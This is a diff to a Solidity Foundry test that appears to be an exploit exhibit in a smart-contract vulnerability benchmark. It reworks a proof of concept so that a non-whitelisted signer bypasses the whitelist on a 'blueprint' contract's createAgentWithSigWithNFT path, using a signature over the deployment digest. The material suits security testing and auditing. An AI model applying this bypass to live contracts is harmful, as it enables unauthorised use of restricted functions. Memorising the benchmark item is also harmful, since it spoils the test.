@@ -1,6 +1,5 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
@@ -9,35 +8,32 @@ contract Exploit_576_L07_r1 is ExhibitHarness {
         _impact("token_decimals", 18);
         _impact("cond_admin_action", 1);
 
-        address attacker = address(0xB0B);
-        uint256 tokenId = 4242;
-        bytes32 pid = bytes32(uint256(0x123456789));
-        string memory proposal = "base64Proposal";
-        string memory serverURL = "https://app.crestal.network";
+        uint256 pk = 0xA11CE;
+        address signer = vm.addr(pk);
 
         MockERC721 nft = new MockERC721();
-        nft.mint(attacker, tokenId);
-
-        // Owner configures the NFT contract used_576_L07_r1 by the unrestricted NFT path.
         blueprint.setNFTContractAddress(address(nft));
+        nft.mint(signer, 1);
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
+        assertFalse(blueprint.isWhitelistUser(signer), "signer should not be whitelisted");
+
+        bytes32 pid = keccak256("crossFunctionSigReuseProject");
+        string memory proposal = "base64Proposal";
+        string memory url = "serverURL";
+        address worker = address(0);
+
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
 
         bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid,
-            proposal,
-            address(0),
-            serverURL,
-            tokenId
+            "createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)",
+            pid, proposal, worker, url, sig, 1
         );
-
-        vm.prank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        bool ok = _bypass("nonWhitelistedCreatesAgentViaSig", address(blueprint), data);
         assertTrue(ok, "bypass failed");
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker became whitelisted");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "agent not created");
-        assertEq(blueprint.getLatestUserProjectID(attacker), pid, "project not set");
+        bytes32 requestID = blueprint.getLatestDeploymentRequestID(signer);
+        assertTrue(requestID != bytes32(0), "agent not created for non-whitelisted signer");
     }
 }
